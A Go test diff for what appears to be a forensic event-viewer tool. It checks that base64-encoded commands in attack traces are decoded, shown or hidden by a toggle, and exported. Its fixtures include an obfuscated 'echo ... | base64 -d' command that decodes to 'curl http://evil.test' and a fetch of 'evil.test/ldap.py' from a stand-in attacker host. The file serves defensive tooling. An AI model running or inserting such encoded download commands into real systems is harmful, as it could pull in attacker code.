@@ -229,3 +229,59 @@ func TestInspectorCacheAndCappedHeader(t *testing.T) {
 		t.Fatalf("expected loading indicator in header")
 	}
 }
+
+func TestTracesDecodedBase64ToggleAndExtractDefault(t *testing.T) {
+	app := &AppState{
+		DBPath:       "case.db",
+		ActiveView:   ViewGraph,
+		FocusPane:    PaneInspector,
+		InspectorTab: TabTraces,
+		ShowDecoded:  true,
+		Detail: &NodeDetail{
+			Node: Node{ID: 1, NodeKey: "host:web01", NodeType: "host", Label: "web01", Severity: "critical"},
+			Traces: []TraceItem{
+				{
+					ID: 1, TraceID: "SEQ-001", Kind: "sequence", Title: "Encoded Exec", Severity: "critical",
+					Steps: []TraceStep{
+						{
+							StepIndex: 1, Stage: "exec", Summary: "Base64 command",
+							EventTS:      "2026-12-01 10:00:00",
+							EventText:    "echo Y3VybCBodHRwOi8vZXZpbC50ZXN0 | base64 -d",
+							EventDecoded: "curl http://evil.test",
+						},
+					},
+				},
+			},
+		},
+	}
+	onOut := RenderScreen(app, 110, 30)
+	if !strings.Contains(onOut, "[B64]") || !strings.Contains(onOut, "curl http://evil.test") || !strings.Contains(onOut, "B:b64 ON") {
+		t.Fatalf("expected decoded base64 text in Traces tab when ShowDecoded=true, got: %s", onOut)
+	}
+
+	app.ShowDecoded = false
+	offOut := RenderScreen(app, 110, 30)
+	if strings.Contains(offOut, "curl http://evil.test") || !strings.Contains(offOut, "press B to show") || !strings.Contains(offOut, "B:b64 OFF") {
+		t.Fatalf("expected hidden base64 prompt in Traces tab when ShowDecoded=false, got: %s", offOut)
+	}
+
+	app.ShowDecoded = true
+	app.openExtractModal()
+	if app.Modal == nil || app.Modal.Fields[0].Value != "node_traces" || app.Modal.Fields[4].Value != "y" {
+		t.Fatalf("expected extract modal to default to node_traces + Decode B64=y, got: %+v", app.Modal)
+	}
+
+	// Verify Lead-Up Trace also displays decoded Base64 sub-line
+	app.Modal = nil
+	app.ActiveView = ViewEvents
+	app.Leadup = &EventLeadup{
+		Target: EventListItem{ID: 7, TS: "2026-12-01 10:00:00", Host: "web01"},
+		Steps: []LeadupStep{
+			{StepIndex: 1, EventID: 7, Stage: "target", IsTarget: true, TS: "2026-12-01 10:00:00", Host: "web01", Text: "echo ...", DecodedText: "curl http://evil.test/ldap.py"},
+		},
+	}
+	luOut := RenderScreen(app, 110, 28)
+	if !strings.Contains(luOut, "curl http://evil.test/ldap.py") || !strings.Contains(luOut, "[B64]") {
+		t.Fatalf("expected Lead-Up Trace to render decoded Base64 line")
+	}
+}
